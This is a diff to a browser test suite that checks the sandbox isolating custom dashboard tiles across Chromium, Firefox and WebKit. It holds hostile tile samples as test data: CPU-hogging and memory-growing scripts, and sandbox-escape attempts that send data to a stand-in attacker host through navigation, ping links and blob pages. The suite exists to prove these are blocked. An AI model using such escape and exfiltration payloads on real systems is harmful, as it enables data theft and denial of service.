@@ -35,6 +35,26 @@
  * doing the same) so that silence means blocked and not "could not have been
  * seen". It runs in CI as the step `tiles-sandbox` (scripts/tiles-sandbox.sh,
  * docs/CI.md).
+ *
+ * In three engines (playwright.tiles.config.mjs): Chromium, Firefox and
+ * WebKit. In WebKit no tile runs yet (core/custom-tiles.js `isWebKit`): there
+ * the one test is that a tile never starts and nothing reaches the attacker's
+ * server, not even a connection (`WEBKIT_OFF`); the notes on WebKit below are
+ * what was seen before. Every other test runs in Chromium and Firefox, with
+ * these differences, each said where it
+ * is made and in docs/CUSTOM-TILES.md ("In other browsers"):
+ *
+ * - the two tests "in a wall's kind of browser" read Chromium's own net log
+ *   from a profile with Chromium's settings: they run in Chromium only
+ *   (`CHROMIUM_ONLY`);
+ * - WebKit: a worker of an opaque origin is handed a cache (empty, its own
+ *   frame's, gone at the next load: tested); a sandboxed page reads an empty
+ *   `document.cookie` where the others throw; a download link reloads the
+ *   frame (the tile is stopped for it); a link to a new window opens a
+ *   connection to the named server and sends nothing (behind the renderer
+ *   only: a tile cannot make a link);
+ * - Firefox: a frame refused a navigation keeps its document without loading
+ *   anything, so the board is not told and has nothing to stop.
  */
 
 import { execFileSync } from 'node:child_process';
@@ -47,6 +67,8 @@ import { join, resolve } from 'node:path';
 import { chromium, expect, test } from '@playwright/test';
 
 const ROOT = resolve(import.meta.dirname, '../..');
+const CHROMIUM_ONLY = 'reads Chromium\'s net log from a profile with Chromium\'s own settings (its early lookups and connections, its "preload pages" switch): Firefox and WebKit keep no such record a test can read, and their sandbox is held by every other test in this file';
+const WEBKIT_OFF = 'no tile runs in WebKit yet (core/custom-tiles.js isWebKit, docs/CUSTOM-TILES.md): a tile frame there opened a connection to a host it named that no test could explain; the WebKit test is "in WebKit no tile starts"';
 const BRIDGE = readFileSync(resolve(ROOT, 'frontend/src/core/custom-tiles.js'), 'utf8');
 
 /** What the admin gave the tile under test: one sensor to read, one lamp to toggle. */
@@ -441,12 +463,62 @@ const TILES = {
       }, 300);
     });`,
 
-  /** Busy for a second, yields for an instant, for ever: every beat is answered. */
+  /** Busy for a second, yields for an instant, for ever: every beat is answered, each a second late. */
   patient: `
     homeframe.ready(function () {
       homeframe.render({ type: 'text', text: 'patient' });
       function burn() { var end = Date.now() + 1000; while (Date.now() < end) { /* busy */ } setTimeout(burn, 0); }
       burn();
+    });`,
+
+  /** Busy in turns too short for the busy budget to see: a fifth of a second's worth of beats waits 20 ms at most. */
+  sly: `
+    homeframe.ready(function () {
+      homeframe.render({ type: 'text', text: 'sly' });
+      function burn() { var end = Date.now() + 20; while (Date.now() < end) { /* busy */ } setTimeout(burn, 0); }
+      burn();
+    });`,
+
+  /**
+   * Takes memory at a pace a test can afford (about 13 MB a second, touched so
+   * it is real), busy for the rest of each turn as a tile filling memory is.
+   */
+  grow: `
+    homeframe.ready(function () {
+      homeframe.render({ type: 'text', text: 'growing' });
+      var keep = [];
+      function step() {
+        var end = Date.now() + 300;
+        var block = new Uint8Array(4 * 1024 * 1024);
+        for (var i = 0; i < block.length; i += 4096) block[i] = 1;
+        keep.push(block);
+        while (Date.now() < end) { /* the rest of its turn */ }
+        setTimeout(step, 0);
+      }
+      step();
+    });`,
+
+  /**
+   * A cache, where a browser hands a worker of an opaque origin one (WebKit):
+   * what is in it at the start, and after this tile wrote to it. The key is
+   * the tile's own name, so two tiles sharing a cache would count each other's.
+   */
+  'bare-cache': `${REPORT}
+    out.settled = false;
+    homeframe.ready(function (context) {
+      var key = 'http://cache.hf-tile-test.example/' + context.tile;
+      later('kept', function () {
+        return caches.open('hf').then(function (cache) {
+          return cache.keys().then(function (before) {
+            return cache.put(key, new Response('written'))
+              .then(function () { return new Promise(function (ok) { setTimeout(ok, 1500); }); })
+              .then(function () { return cache.keys(); })
+              .then(function (after) { return before.length + ' before, ' + after.length + ' after'; });
+          });
+        });
+      });
+      setTimeout(function () { out.settled = true; show(); }, 2500);
+      show();
     });`,
 
   /** Takes memory until something gives: buffers (outside the script heap), touched so they are real. */
@@ -541,6 +613,7 @@ const INSIDE = {
       node.textContent = JSON.stringify(out);
     }
     attempt('cookie', function () { return document.cookie; });
+    attempt('cookieWrite', function () { document.cookie = 'inside=written; path=/'; return document.cookie; });
     attempt('localStorage', function () { return localStorage.getItem('board-secret'); });
     attempt('sessionStorage', function () { return sessionStorage.length; });
     attempt('indexedDB', function () { return indexedDB.open('x'); });
@@ -596,6 +669,7 @@ const INSIDE = {
    */
   escape: `
     var EVIL = '__EVIL__';
+    var LEFT_OUT = __LEFT_OUT__;
     var out = { settled: false };
     function show() {
       var node = document.getElementById('report') || document.body.appendChild(document.createElement('pre'));
@@ -603,6 +677,8 @@ const INSIDE = {
       node.textContent = JSON.stringify(out);
     }
     function attempt(name, fn) {
+      // Run in a test of its own (ALONE, below), where its engine's answer is asserted.
+      if (LEFT_OUT.indexOf(name) !== -1) { out[name] = 'ALONE'; return; }
       try { var got = fn(); out[name] = 'GOT:' + String(got).slice(0, 80); } catch (error) { out[name] = 'BLOCKED:' + error.name; }
     }
     function later(name, fn) {
@@ -820,10 +896,11 @@ const OTHER_PLACEMENT = {
  */
 const BOARD = `<!doctype html><html><head><meta charset="utf-8"><title>board</title></head><body>
 <p id="secret">board-dom-secret</p>
+<button id="board-button" type="button">board</button>
 <div id="card" style="width:320px;height:200px"></div>
 <div id="card2" style="width:320px;height:200px"></div>
 <script type="module">
-  import { canSandbox, createBridge, messageFrom } from '/custom-tiles.js';
+  import { canSandbox, createBridge, isWebKit, messageFrom } from '/custom-tiles.js';
   document.cookie = 'hf_csrf=board-cookie-secret; path=/';
   localStorage.setItem('board-secret', 'board-storage-secret');
   const states = ${JSON.stringify({ ...STATES, 'sensor.other_tiles_secret': { state: 'other-tile-secret', attributes: {} } })};
@@ -832,9 +909,18 @@ const BOARD = `<!doctype html><html><head><meta charset="utf-8"><title>board</ti
   window.__beats = 0;
   setInterval(() => { window.__beats += 1; }, 50);
   window.__foreign = 0;
+  // Something of the board's own to press: a board that takes no press is frozen for whoever stands at it.
+  window.__presses = 0;
+  document.getElementById('board-button').addEventListener('click', () => { window.__presses += 1; });
 
   function mount(card, tile, placement) {
     const record = { stopped: null, calls: [], states, canSandbox: canSandbox(), bridge: null };
+    // As the board does (pages/window-custom.js): no tile in WebKit yet, and no frame for it.
+    if (isWebKit()) {
+      record.stopped = 'not-in-browser';
+      document.getElementById(card).textContent = 'not in this browser';
+      return record;
+    }
     const frame = document.createElement('iframe');
     frame.setAttribute('sandbox', 'allow-scripts');
     frame.setAttribute('referrerpolicy', 'no-referrer');
@@ -960,6 +1046,10 @@ const leaks = () => [
   ...(stunPackets ? [`${stunPackets} STUN packet(s)`] : []),
 ];
 
+test.beforeEach(({ browserName }, testInfo) => {
+  test.skip(browserName === 'webkit' && !testInfo.title.startsWith('in WebKit'), WEBKIT_OFF);
+});
+
 async function open(page, tile, also = '') {
   const address = `${base}/board?tile=${tile}${also ? `&also=${also}` : ''}`;
   // Twice: the second load carries the session cookie the first one set.
@@ -1006,6 +1096,19 @@ async function beatsIn(page, ms) {
   await page.waitForTimeout(ms);
   return (await page.evaluate(() => window.__beats)) - before;
 }
+
+test('in WebKit no tile starts: no frame, nothing of the tile fetched, and not even a connection to the attacker\'s server', async ({ page, browserName }) => {
+  test.skip(browserName !== 'webkit', 'the other engines run the tiles: every other test');
+  await open(page, 'bare-network', 'good');
+  await page.waitForTimeout(4000);
+  expect(await page.evaluate(() => window.__tile.stopped)).toBe('not-in-browser');
+  expect(await page.evaluate(() => window.__other.stopped)).toBe('not-in-browser');
+  expect(await page.locator('iframe').count()).toBe(0);
+  expect(page.frames()).toHaveLength(1);
+  expect(hits.filter((hit) => hit.path.startsWith('/frame/'))).toEqual([]);
+  expect(leaks()).toEqual([]);
+  expect(evilHits).toEqual([]);
+});
 
 /* --- a tile that keeps to the API --------------------------------------------- */
 
@@ -1133,7 +1236,7 @@ test('a hostile tile has no page: nothing of the board, no cookies or storage, n
   expect(await strangers(await innerFrame(page))).toEqual([]);
 });
 
-test('the worker inherits the frame\'s policy: with the API\'s own removals off, still no network, no imported code, no worker that has any', async ({ page }) => {
+test('the worker inherits the frame\'s policy: with the API\'s own removals off, still no network, no imported code, no worker that has any', async ({ page, browserName }) => {
   await open(page, 'bare-network');
   const out = await reportOf(tileFrame(page), (report) => report.settled);
   const note = JSON.stringify(out, null, 1);
@@ -1141,11 +1244,16 @@ test('the worker inherits the frame\'s policy: with the API\'s own removals off,
   // The measure: nothing arrived anywhere.
   expect(leaks(), note).toEqual([]);
   for (const name of ['evalString', 'newFunction', 'importRemote', 'importBlob', 'importData', 'fetch', 'fetchNoCors', 'fetchBoard',
-    'xhr', 'webSocket', 'eventSource', 'beacon', 'nestedData', 'nestedRemote', 'indexedDB', 'caches', 'storage', 'cookieStore',
+    'xhr', 'webSocket', 'eventSource', 'beacon', 'nestedData', 'nestedRemote', 'indexedDB', 'storage', 'cookieStore',
     'fontFace', 'importDynamic', 'importDynamicData', 'importDynamicBlob', 'moduleWorker', 'webSocketStream', 'wasm',
     'locks', 'usb', 'hid', 'serial']) {
     expect(out[name], `${name} ${note}`).toMatch(/^BLOCKED:/);
   }
+  // WebKit hands a worker of an opaque origin a cache, where Chromium and Firefox
+  // refuse. It is the API's removal that takes it from a tile there (the hostile
+  // tile's test, in every engine), and what it would hold is measured in the test
+  // after this one: nothing from another tile, nothing from before the last load.
+  expect(out.caches, `caches ${note}`).toMatch(browserName === 'webkit' ? /^(BLOCKED:|GOT:opened$)/ : /^BLOCKED:/);
   // A shared worker, where there is one, is under the policy too; no shared memory (so no fine clock).
   expect(out.sharedWorker, note).not.toMatch(/^GOT/);
   expect(out.sharedMemory, note).toMatch(/:false$|^BLOCKED/);
@@ -1156,6 +1264,23 @@ test('the worker inherits the frame\'s policy: with the API\'s own removals off,
   expect(out.nestedBlob, note).not.toMatch(/GOT:(GOT|IMPORTED)/);
   expect(out.webTransport, note).not.toMatch(/^PENDING/);
   expect(await stoppedOf(page)).toBeNull();
+});
+
+test('a cache a browser hands the worker holds nothing from the tile beside it and nothing from before the last load', async ({ page }) => {
+  // With the API's removals off. Three loads: `open` makes two, each tile writing its own entry.
+  await open(page, 'bare-cache', 'bare-cache');
+  const kept = async () => [
+    (await reportOf(tileFrame(page), (report) => report.settled)).kept,
+    (await reportOf(otherFrame(page), (report) => report.settled)).kept,
+  ];
+  const second = await kept();
+  await page.goto(`${base}/board?tile=bare-cache&also=bare-cache`);
+  const third = await kept();
+  for (const said of [...second, ...third]) {
+    // Refused outright (Chromium, Firefox), or empty at the start and holding only what this tile put there.
+    expect(said, JSON.stringify({ second, third })).toMatch(/^(BLOCKED:|GOT:0 before, 1 after$)/);
+  }
+  expect(leaks()).toEqual([]);
 });
 
 /* --- the card: a tree, and nothing that is not one ------------------------------- */
@@ -1356,15 +1481,53 @@ for (const tile of ['spin', 'spin-first', 'spin-shout']) {
   });
 }
 
-test('LIMIT: a tile that yields inside the beat keeps a processor busy and is not stopped; the board and the tile beside it do not notice', async ({ page }) => {
-  // docs/CUSTOM-TILES.md, "What is not covered": a page cannot measure or cap a worker's processor time.
-  await open(page, 'patient', 'good');
-  await expect(tileFrame(page).locator('.hf-text')).toHaveText('patient');
+for (const tile of ['patient', 'grow']) {
+  test(`a tile that keeps its thread busy is terminated inside the busy budget, and the board takes a press before and after: ${tile}`, async ({ page }) => {
+    // patient: busy for a second, a yield, for ever (it answers every beat, late). grow: the same, taking memory as it goes.
+    await open(page, tile, 'good');
+    await expect(otherFrame(page).locator('.hf-text.size-xl')).toHaveText('other-tile-secret');
+    // While it runs: the board's own thread keeps its time, and a press on the board lands.
+    await page.locator('#board-button').click();
+    expect(await page.evaluate(() => window.__presses)).toBe(1);
+    expect(await beatsIn(page, 1000)).toBeGreaterThan(10);
+    const started = Date.now();
+    await expect.poll(() => stoppedOf(page), { timeout: 20000, intervals: [100] }).toBe('unresponsive');
+    // More than half of five seconds spent busy: ended within a few seconds, not when the page dies.
+    expect(Date.now() - started).toBeLessThan(12000);
+    await expect(page.locator('#card iframe')).toHaveCount(0);
+    await page.locator('#board-button').click();
+    expect(await page.evaluate(() => window.__presses)).toBe(2);
+    expect(await beatsIn(page, 1000)).toBeGreaterThan(10);
+    // The tile beside it never noticed, and still draws what it is told.
+    expect(await page.evaluate(() => window.__other.stopped)).toBeNull();
+    await page.evaluate(() => window.__other.bridge.states({ ...window.__other.states, 'sensor.other_tiles_secret': { state: 'still-here', attributes: {} } }));
+    await expect(otherFrame(page).locator('.hf-text.size-xl')).toHaveText('still-here');
+  });
+}
+
+test('LIMIT: a tile that is busy in turns of a fiftieth of a second keeps a processor busy and is not stopped; the board and the tile beside it do not notice', async ({ page }) => {
+  // docs/CUSTOM-TILES.md, "What is not covered": seen from outside, a thread that yields this often looks idle.
+  await open(page, 'sly', 'good');
+  await expect(tileFrame(page).locator('.hf-text')).toHaveText('sly');
   await expect(otherFrame(page).locator('.hf-text.size-xl')).toHaveText('other-tile-secret');
-  expect(await beatsIn(page, 6000)).toBeGreaterThan(90);
+  expect(await beatsIn(page, 8000)).toBeGreaterThan(120);
   expect(await stoppedOf(page)).toBeNull();
+  await page.locator('#board-button').click();
+  expect(await page.evaluate(() => window.__presses)).toBe(1);
   await page.evaluate(() => window.__other.bridge.states({ ...window.__other.states, 'sensor.other_tiles_secret': { state: 'still-here', attributes: {} } }));
   await expect(otherFrame(page).locator('.hf-text.size-xl')).toHaveText('still-here');
+});
+
+test('a tile that keeps to the API is never taken for a busy one: twenty seconds of state changes', async ({ page }) => {
+  await open(page, 'good', 'good');
+  await expect(tileFrame(page).locator('.hf-text.size-xl')).toHaveText('21.5 °C');
+  for (let round = 0; round < 20; round += 1) {
+    await page.evaluate((n) => window.__bridge.states({ ...window.__tile.states, 'sensor.outdoor_temperature': { state: String(n), attributes: { unit_of_measurement: '°C' } } }), round);
+    await page.waitForTimeout(1000);
+  }
+  await expect(tileFrame(page).locator('.hf-text.size-xl')).toHaveText('19 °C');
+  expect(await stoppedOf(page)).toBeNull();
+  expect(await page.evaluate(() => window.__other.stopped)).toBeNull();
 });
 
 test('ports, buffers and a canvas riding on a tile\'s messages go no further than the keeper', async ({ page }) => {
@@ -1419,7 +1582,7 @@ test('the frame ends a spinning worker itself, within its own budget, before the
   await expect(tileFrame(page).locator('.hf-text')).toHaveText('spinning');
   const started = Date.now();
   await expect.poll(() => stoppedOf(page), { timeout: 15000, intervals: [100] }).toBe('unresponsive');
-  // Two missed beats of 1.5 s; the board's own ping would take 10 s.
+  // A beat unanswered for three seconds; the board's own ping would take 10 s.
   expect(Date.now() - started).toBeLessThan(7000);
 });
 
@@ -1460,16 +1623,23 @@ test('the frame address opened by hand is still sandboxed, and runs no tile', as
  * running a page's worth of attempts *inside the tile's frame* from the test.
  */
 
-test('behind the renderer: the frame\'s page reaches nothing of the board, its cookies, its storage or the network', async ({ page }) => {
+test('behind the renderer: the frame\'s page reaches nothing of the board, its cookies, its storage or the network', async ({ page, browserName }) => {
   await open(page, 'good');
   const frame = await inside(page, INSIDE.hostile);
   const report = frame.locator('#report');
   await expect(report).toContainText('"pending":0', { timeout: 20000 });
   const out = JSON.parse(await report.textContent());
   expect(out.origin).toBe('null');
-  for (const name of ['cookie', 'localStorage', 'sessionStorage', 'indexedDB']) {
+  for (const name of ['localStorage', 'sessionStorage', 'indexedDB']) {
     expect(out[name], name).toMatch(/^BLOCKED:/);
   }
+  // WebKit answers a sandboxed page's `document.cookie` with an empty string and
+  // drops what is written to it, where Chromium and Firefox throw: nothing read,
+  // nothing kept, and nothing of it at the server or in the board's own cookies.
+  for (const name of ['cookie', 'cookieWrite']) {
+    expect(out[name], name).toMatch(browserName === 'webkit' ? /^(BLOCKED:|GOT:$)/ : /^BLOCKED:/);
+  }
+  expect(await page.evaluate(() => document.cookie)).not.toContain('inside=');
   for (const name of ['parentDocument', 'parentParentDocument', 'topDocument', 'topStorage', 'topCookie', 'topBridge']) {
     expect(out[name], name).toMatch(/^BLOCKED:/);
   }
@@ -1488,9 +1658,18 @@ test('behind the renderer: the frame\'s page reaches nothing of the board, its c
   expect(leaks()).toEqual([]);
   expect(new URL(page.url()).pathname).toBe('/board');
   await expect(page.locator('#secret')).toHaveText('board-dom-secret');
+  // And the next request to the board's server carries no cookie the frame's page wrote.
+  await page.reload();
+  expect(hits.filter((hit) => hit.cookie.includes('inside='))).toEqual([]);
 });
 
-test('behind the renderer: no way out through other windows, links, forms, hints, workers or the device', async ({ page, context }) => {
+/**
+ * What WebKit answers in its own way, each run alone in the tests after this
+ * one (in every engine) so that the rest of the list can be read there too.
+ */
+const ALONE = ['anchor_blank', 'anchorPing', 'download'];
+
+test('behind the renderer: no way out through other windows, links, forms, hints, workers or the device', async ({ page, context, browserName }) => {
   const pages = [];
   context.on('page', (opened) => pages.push(opened));
   let downloads = 0;
@@ -1499,7 +1678,7 @@ test('behind the renderer: no way out through other windows, links, forms, hints
   page.on('dialog', (dialog) => { dialogs += 1; dialog.dismiss().catch(() => {}); });
   await open(page, 'good', 'good');
   await expect(otherFrame(page).locator('.hf-text.size-xl')).toHaveText('other-tile-secret');
-  const frame = await inside(page, INSIDE.escape);
+  const frame = await inside(page, INSIDE.escape.replace('__LEFT_OUT__', JSON.stringify(browserName === 'webkit' ? ALONE : [])));
   const report = frame.locator('#report');
   await expect(report).toContainText('"settled":true', { timeout: 20000 });
   const out = JSON.parse(await report.textContent());
@@ -1540,6 +1719,50 @@ test('behind the renderer: no way out through other windows, links, forms, hints
   expect(await page.evaluate(() => window.__other.stopped)).toBeNull();
 });
 
+const ADD = `var EVIL = '__EVIL__'; function add(tag, attrs) { var node = document.createElement(tag); for (var key in attrs) node.setAttribute(key, attrs[key]); document.body.appendChild(node); return node; }`;
+
+test('behind the renderer: a download link saves nothing and sends nothing', async ({ page, context, browserName }) => {
+  const pages = [];
+  context.on('page', (opened) => pages.push(opened));
+  let downloads = 0;
+  page.on('download', () => { downloads += 1; });
+  await open(page, 'good');
+  await expect(tileFrame(page).locator('.hf-text.size-xl')).toHaveText('21.5 °C');
+  await inside(page, `${ADD} add('a', { href: 'data:text/plain,leak', download: 'leak.txt' }).click();`).catch(() => {});
+  await page.waitForTimeout(2500);
+  expect(downloads).toBe(0);
+  expect(pages).toEqual([]);
+  expect(leaks()).toEqual([]);
+  // Chromium and Firefox drop the press. WebKit takes it for the frame going
+  // somewhere, which the policy refuses: the frame loads again, and the tile is stopped for it.
+  expect(await stoppedOf(page)).toBe(browserName === 'webkit' ? 'navigation' : null);
+});
+
+for (const [name, js] of Object.entries({
+  anchor_blank: `add('a', { href: EVIL + '/evil?anchor_blank', target: '_blank' }).click();`,
+  anchorPing: `add('a', { href: EVIL + '/evil?ping-href', ping: EVIL + '/evil?ping', target: '_blank' }).click();`,
+})) {
+  test(`behind the renderer: a link to a new window opens none and no request is made: ${name}`, async ({ page, context, browserName }) => {
+    const pages = [];
+    context.on('page', (opened) => pages.push(opened));
+    await open(page, 'good');
+    await expect(tileFrame(page).locator('.hf-text.size-xl')).toHaveText('21.5 °C');
+    await inside(page, `${ADD} ${js}`).catch(() => {});
+    await page.waitForTimeout(2500);
+    expect(pages).toEqual([]);
+    expect(page.frames().map((frame) => frame.url()).filter((url) => url.includes('/evil'))).toEqual([]);
+    expect(await stoppedOf(page)).toBeNull();
+    // LIMIT, WebKit only (docs/CUSTOM-TILES.md, "In other browsers"): before it
+    // refuses the new window, WebKit opens a connection to the server the link
+    // names. No request is sent on it: the server learns that somebody
+    // connected, nothing else. Behind the renderer only: a tile has no page to
+    // put a link in, and no tree carries one. If WebKit stops, the first line
+    // holds for it too and this branch can go.
+    if (browserName === 'webkit') expect(leaks().filter((leak) => leak !== '(connection)')).toEqual([]);
+    else expect(leaks()).toEqual([]);
+  });
+}
+
 for (const [name, js] of Object.entries({
   href: `location.href = '__EVIL__/evil?leak=' + encodeURIComponent('what it was shown');`,
   metaRefresh: `var meta = document.createElement('meta'); meta.httpEquiv = 'refresh'; meta.content = '0;url=__EVIL__/evil?meta-refresh'; document.head.appendChild(meta);`,
@@ -1550,7 +1773,7 @@ for (const [name, js] of Object.entries({
   blob: `location.href = URL.createObjectURL(new Blob(['<script>fetch("__EVIL__/evil?blob")</scr' + 'ipt>'], { type: 'text/html' }));`,
   reload: `location.reload();`,
 })) {
-  test(`behind the renderer: the tile's frame cannot be sent anywhere: ${name}`, async ({ page, context }) => {
+  test(`behind the renderer: the tile's frame cannot be sent anywhere: ${name}`, async ({ page, context, browserName }) => {
     const pages = [];
     context.on('page', (opened) => pages.push(opened));
     await open(page, 'good');
@@ -1563,7 +1786,11 @@ for (const [name, js] of Object.entries({
     // Stopped for it, or still its own document: never anything else in the frame.
     const stopped = await stoppedOf(page);
     expect([null, 'navigation']).toContain(stopped);
-    if (name === 'href') expect(stopped).toBe('navigation');
+    // Chromium and WebKit load something in the frame when they refuse (a second
+    // load: the relay tells the board, the tile is stopped). Firefox refuses and
+    // loads nothing: the frame is still the tile's own document, drawing its card.
+    if (name === 'href' && browserName !== 'firefox') expect(stopped).toBe('navigation');
+    if (stopped === null) await expect(tileFrame(page).locator('.hf-text.size-xl')).toHaveText('21.5 °C');
   });
 }
 
@@ -1685,7 +1912,8 @@ async function inARegularProfile({ predict = true, tile = 'good', injected = nul
  * where the hole was measured, and the browser's own record shows no name it
  * chose was ever looked up and no request was made.
  */
-test('in a wall\'s kind of browser nothing a tile names is looked up or asked for: no hint, no request, no packet, and the device says no', async () => {
+test('in a wall\'s kind of browser nothing a tile names is looked up or asked for: no hint, no request, no packet, and the device says no', async ({ browserName }) => {
+  test.skip(browserName !== 'chromium', CHROMIUM_ONLY);
   const run = await inARegularProfile({ predict: true, tile: 'bare-names' });
   const note = JSON.stringify(run);
   // Controls first: a page without the policy did all of it, so silence below means something.
@@ -1720,7 +1948,8 @@ test('in a wall\'s kind of browser nothing a tile names is looked up or asked fo
 const KNOWN_HINTS = ['leak-link-dns-prefetch', 'leak-link-preconnect', 'leak-link-prerender'];
 const viaPrerender = (request) => request.path.includes('prerender') && (request.purpose.includes('prefetch') || request.purpose === '(other server)');
 
-test('behind the renderer: a hint placed in the frame\'s page by hand is the one thing Chromium still acts on', async () => {
+test('behind the renderer: a hint placed in the frame\'s page by hand is the one thing Chromium still acts on', async ({ browserName }) => {
+  test.skip(browserName !== 'chromium', CHROMIUM_ONLY);
   const run = await inARegularProfile({ predict: true, tile: 'good', injected: INSIDE.names });
   const note = JSON.stringify(run);
   expect(run.seen, note).toEqual(expect.arrayContaining(['control-dns-prefetch', 'control-preconnect', 'control-img', 'control-stun']));
